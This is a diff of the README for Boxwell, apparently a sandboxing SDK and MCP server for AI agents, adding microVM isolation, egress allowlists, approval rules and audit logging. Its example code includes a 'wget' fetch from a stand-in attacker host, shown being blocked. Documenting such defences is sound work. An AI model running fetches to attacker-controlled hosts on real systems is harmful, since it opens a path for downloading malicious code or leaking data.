@@ -6,25 +6,35 @@
 **Secure sandboxes for AI agents — on your laptop, your own Kubernetes cluster, or the cloud.**
 
 AI agents write code, and that code has to run somewhere that can't hurt you. Boxwell gives your agent one API (TypeScript SDK or
-MCP server) for isolated sandboxes that are **locked down by default**: no network, no Linux capabilities, no credentials inside,
-and a lifetime enforced outside your process.
-Run them locally with Docker or Podman, self-hosted on Kubernetes, or on cloud providers — and switch with one line.
+MCP server) for isolated sandboxes that are **locked down by default** — no network, no Linux capabilities, no credentials inside,
+a lifetime enforced outside your process — plus the controls you need before letting an agent loose:
+
+- **MicroVMs on your own cluster** (Kata Containers): every sandbox gets its own kernel.
+- **Domain allowlists**: "may reach PyPI and nothing else", enforced outside the sandbox.
+- **Policy, human approvals and an audit log** for every command, file and port.
+
+Run sandboxes locally with Docker or Podman, self-hosted on Kubernetes, or on cloud providers — and switch with one line.
 
 ```ts
-import { Boxwell, DockerProvider, KubernetesProvider } from "boxwell";
+import { Boxwell, DockerProvider, KubernetesProvider, jsonlAuditLog } from "boxwell";
 
-const bw = new Boxwell({ providers: [new KubernetesProvider(), new DockerProvider()] });
+const bw = new Boxwell({
+  providers: [new KubernetesProvider({ runtimeClassName: "kata-clh-runtime-rs" }), new DockerProvider()],
+  policy: { internet: "deny", rules: [{ action: "command", match: "^git push", decision: "ask" }] },
+  audit: jsonlAuditLog("audit.jsonl"),
+});
 
-const box = await bw.create({ preset: "python", timeoutSec: 600 }); // your cluster, or local Docker if it's down
-await box.writeFile("/work/main.py", "print(sum(range(10)))");
-const r = await box.exec("python3 main.py", { cwd: "/work" });
-console.log(r.stdout, r.exitCode, box.provider);                    // "45\n" 0 "kubernetes"
-await box.destroy();
+// A microVM sandbox that can reach PyPI — and nothing else.
+const box = await bw.create({ preset: "python", requires: { isolation: "microvm" }, egress: { allow: ["pypi.org", "*.pythonhosted.org"] } });
+await box.exec("pip install -q requests");                 // exit 0  ✅ allowed
+await box.exec("wget -q -O- https://attacker.example");    // exit 1  ❌ blocked by the egress proxy
+await box.exec("git push origin main");                    // throws PolicyError: needs a human's approval
+await box.destroy();                                       // every step above is in audit.jsonl
 ```
 
-> **Status: 0.1.0, early but tested.** Docker, Podman, Kubernetes and Kubernetes + Kata (microVMs) pass the same conformance suite
+> **Status: 0.1.0, early but tested.** Docker, Podman, Kubernetes and Kubernetes + Kata microVMs pass the same conformance suite
 > against the real engines on every push (CI) — including egress allowlists enforced on real networks. gVisor, E2B and Daytona are
-> built but **not yet verified** against real engines/APIs — see [Providers](#providers).
+> built but **not yet verified** — see [Providers](#providers).
 
 ---
 
@@ -36,8 +46,9 @@ Needs Node.js ≥ 22 and Docker running. Add the MCP server to Claude Code:
 claude mcp add boxwell -- npx -y -p github:0xkaushik-ai/boxwell boxwell-mcp
 ```
 
-Then ask Claude to *"create a python sandbox, write a script that prints the first 20 primes and run it"*. Every sandbox it creates
-has no network unless it asks for one, and is destroyed when the session ends. Works the same in Cursor, Claude Desktop and any
+Then ask Claude to *"create a python sandbox that can only reach PyPI, install requests and fetch example.com"* — it gets the install
+and is blocked on the fetch. Every sandbox it creates has no network unless it asks for one, and is destroyed when the session ends.
+Add `BOXWELL_POLICY=policy.json` and `BOXWELL_AUDIT_LOG=audit.jsonl` for rules, approval prompts and an audit trail. Works the same in Cursor, Claude Desktop and any
 other MCP client — see [MCP server](#mcp-server).
 
 ## What makes it different
@@ -48,9 +59,9 @@ other MCP client — see [MCP server](#mcp-server).
 | 🧱 **Isolation you can require** | Every provider declares its isolation level (`container < gvisor < microvm`). Ask for `isolation: "microvm"` before running untrusted code and Boxwell will never fall back to a plain container. **MicroVMs on your own cluster** with Kata Containers: each sandbox gets its own kernel. |
 | 🛡️ **Policy, approvals, audit log** | One policy for every provider: isolation floor, internet off/ask, domain ceiling, max lifetime, and rules for commands, files and ports (`allow` / `ask` / `deny`). "Ask" goes to your approver — or, over MCP, to the human as an approval prompt. Every operation lands in an audit log. |
 | 🏠 **Self-hostable** | Docker, Podman and Kubernetes adapters need no cloud account, no API key and no extra dependencies — your code never leaves your infrastructure. |
-| ✅ **Verified, not just written** | Every adapter must pass one shared conformance suite (files, streaming, timeouts, background processes, ports, network-off) against the real backend. The status table below says exactly what is verified. |
+| ✅ **Verified, not just written** | Every adapter must pass one shared conformance suite (files, streaming, timeouts, background processes, ports, network-off, egress allowlist: no bypass, no DNS) against the real backend. The status table below says exactly what is verified. |
 | 🔀 **One API, many providers** | Same calls everywhere; portable presets (`python`, `node`, `base`); automatic fallback when a provider is down; `fastest` / `cheapest` routing; a built-in benchmark harness. |
-| 🤖 **Agent-ready** | Background processes, dev-server ports reachable from your machine, directory listing — plus an MCP server with 13 tools. |
+| 🤖 **Agent-ready** | Background processes, dev-server ports reachable from your machine, directory listing — plus an MCP server with 14 tools. |
 
 ## Install
 
@@ -73,7 +84,7 @@ Requires Node.js ≥ 22. Local providers need Docker or Podman; the Kubernetes p
 | Docker (local) | `docker` | `DockerProvider` | `container` (shared kernel) | – | ✅ | ✅ Conformance suite in CI |
 | [Podman](https://podman.io) (local, rootless) | `podman` | `PodmanProvider` | `container` | – | ✅ | ✅ Conformance suite in CI |
 | [Kubernetes](https://kubernetes.io) (self-hosted) | `kubernetes` | `KubernetesProvider` | `container`; `gvisor` / `microvm` via RuntimeClass | – | ✅ | ✅ Conformance suite in CI (minikube + Calico) |
-| Kubernetes + [Kata Containers](https://katacontainers.io) | `kubernetes-kata` | `KubernetesProvider({ runtimeClassName: "kata-clh-runtime-rs" })` | `microvm` (own kernel, Cloud Hypervisor) | – | ✅ | ✅ Conformance suite in CI (minikube + Kata 4.4) |
+| Kubernetes + [Kata Containers](https://katacontainers.io) | `kubernetes-kata` | `KubernetesProvider({ runtimeClassName: "kata-clh-runtime-rs" })` | `microvm` (own kernel, Cloud Hypervisor) | – | ✅ | ✅ Conformance suite in CI (minikube + Kata 4.4 on a KVM runner) |
 | Docker + [gVisor](https://gvisor.dev) (local) | `gvisor` | `GVisorProvider` | `gvisor` (user-space kernel) | – | ✅ | 🧪 Experimental — unit-tested; not yet run on a real runsc engine |
 | Podman + gVisor (local) | `podman-gvisor` | `PodmanProvider({ runtime: "runsc" })` | `gvisor` | – | ✅ | 🧪 Experimental — as above |
 | Kubernetes + gVisor | `kubernetes-gvisor` | `KubernetesProvider({ runtimeClassName: "gvisor" })` | `gvisor` | – | ✅ | 🧪 Experimental — needs a cluster with the gVisor RuntimeClass |
